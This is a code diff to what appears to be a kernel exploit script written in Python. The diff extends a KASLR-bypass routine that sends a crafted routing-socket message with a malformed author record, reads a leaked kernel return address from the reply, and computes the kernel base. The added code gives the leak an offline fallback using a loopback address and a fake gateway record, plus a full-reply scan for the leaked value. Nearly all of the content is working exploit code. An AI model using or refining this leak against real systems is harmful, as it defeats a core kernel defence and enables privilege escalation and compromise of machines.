@@ -337,14 +337,24 @@ def sockaddr_len(ln):
 def leak_kernel_base():
     global kbase, off
     dst_len = 88
-    author_offset = 152 + sockaddr_len(dst_len)
-    msg_len = author_offset + 256
     author_index = 6
     ret_slot = 184
 
+    # Fully offline fallback, modeled on ufm42's wobkot fix (a1d5b0a):
+    # when no interface has an address, send a real 16-byte sockaddr_in
+    # for 127.0.0.1 plus a fake gateway record (rtm_addrs = RTA_DST |
+    # RTA_GATEWAY | RTA_AUTHOR = 0x43) instead of the interface-address
+    # record, so the kernel's route handling stays on a path that works
+    # without an active network.
     dst = first_interface_address()
-    if not dst:
-        raise Exception("kaslr: no interface has an address")
+    offline = dst is None
+    if offline:
+        stage("kaslr: no interface address, trying offline routing shape")
+
+    addr_off = 152
+    gw_off = addr_off + (16 if offline else 0)
+    author_offset = gw_off + (dst_len if offline else sockaddr_len(dst_len))
+    msg_len = author_offset + 256
 
     fd = sysint(sc.syscalls.socket, AF_ROUTE, SOCK_RAW, 0)
     if fd < 0:
@@ -360,17 +370,29 @@ def leak_kernel_base():
     msg[1:2] = struct.pack("<B", (msg_len >> 8) & 0xFF)
     msg[2:3] = b"\x05"  # rtm_version
     msg[3:4] = b"\x04"  # rtm_get
-    p32(msg, 12, 0x41)  # rta_dst | rta_author
+    p32(msg, 12, 0x43 if offline else 0x41)  # rta_dst | rta_gateway | rta_author, or rta_dst | rta_author
     p32(msg, 20, 0x1234)  # rtm_seq
-    msg[152:153] = struct.pack("<B", dst_len)
-    msg[153:154] = struct.pack("<B", AF_INET)
-    ip = ((dst[3] & M32) << 24) | ((dst[2]) << 16) | ((dst[1]) << 8) | dst[0]
-    p32(msg, 156, ip)
+
+    if offline:
+        msg[addr_off : addr_off + 1] = struct.pack("<B", 16)  # sa_len
+        msg[addr_off + 1 : addr_off + 2] = struct.pack("<B", AF_INET)  # sa_family
+        msg[addr_off + 2 : addr_off + 4] = struct.pack("<H", 0)  # sin_port
+        p32(msg, addr_off + 4, 0x0100007F)  # 127.0.0.1
+        msg[gw_off : gw_off + 1] = struct.pack("<B", dst_len)  # fake gateway record
+        msg[gw_off + 1 : gw_off + 2] = struct.pack("<B", AF_INET)
+    else:
+        msg[addr_off : addr_off + 1] = struct.pack("<B", dst_len)
+        msg[addr_off + 1 : addr_off + 2] = struct.pack("<B", AF_INET)
+        ip = ((dst[3] & M32) << 24) | ((dst[2]) << 16) | ((dst[1]) << 8) | dst[0]
+        p32(msg, addr_off + 4, ip)
     msg[author_offset : author_offset + 1] = struct.pack("<B", 255)
     msg[author_offset + 1 : author_offset + 2] = struct.pack("<B", AF_INET6)
 
     if sysint(sc.syscalls.write, fd, msg, msg_len) < 0:
-        raise Exception("kaslr: routing socket rejected the request")
+        raise Exception(
+            "kaslr: routing socket rejected the request"
+            + (" (offline shape)" if offline else "")
+        )
 
     reply = alloc(4096)
     ln = 0
@@ -393,17 +415,55 @@ def leak_kernel_base():
                 author = cursor
                 break
             cursor += sockaddr_len(reply[cursor])
+
+    def is_expected_ret(value):
+        return ((value >> 32) == 0xFFFFFFFF and
+                (value & 0xFFFF) == (off["kaslr"]["retLow16"] & 0xFFFF))
+
+    ret = 0
+    saw_ret = False
     if author == 0 or author + 200 > ln:
-        raise Exception("kaslr: reply carries no author record")
+        if not offline:
+            raise Exception("kaslr: reply carries no author record")
+    else:
+        ret = q64(reply, author + ret_slot)
+        saw_ret = True
 
-    ret = q64(reply, author + ret_slot)
+    if not is_expected_ret(ret):
+        # Offline shape only: the kernel may place the leak at a different
+        # offset in the reply. Scan the whole reply and only accept it when
+        # exactly one value matches the strict kernel-address signature, so a
+        # wrong kbase can never be computed from an ambiguous match. The
+        # online path keeps its original fail-fast behavior.
+        if not offline:
+            raise Exception(
+                "kaslr: author+%d = %#x is not the expected return address"
+                % (ret_slot, ret)
+            )
+        found = 0
+        hits = 0
+        for at in range(0, ln - 7):
+            value = u32(reply, at) | (u32(reply, at + 4) << 32)
+            if is_expected_ret(value):
+                hits += 1
+                found = value
+                if hits > 1:
+                    break
+        if hits != 1:
+            if saw_ret:
+                detail = "author+%d = %#x" % (ret_slot, ret)
+            elif author == 0:
+                detail = "the reply carries no author record"
+            else:
+                detail = "the reply is too short"
+            raise Exception(
+                "kaslr: %s does not hold the expected return address (scan hits: %d)"
+                % (detail, hits)
+            )
+        stage("kaslr: return address recovered by full-reply scan")
+        ret = found
+
     kaslr = off["kaslr"]
-    if (ret >> 48) != 0xFFFF or (ret & 0xFFFF) != (kaslr["retLow16"] & 0xFFFF):
-        raise Exception(
-            "kaslr: author+%d = %#x is not the expected return address"
-            % (ret_slot, ret)
-        )
-
     kbase = (ret - kaslr["retStatic"]) & M64
 
 
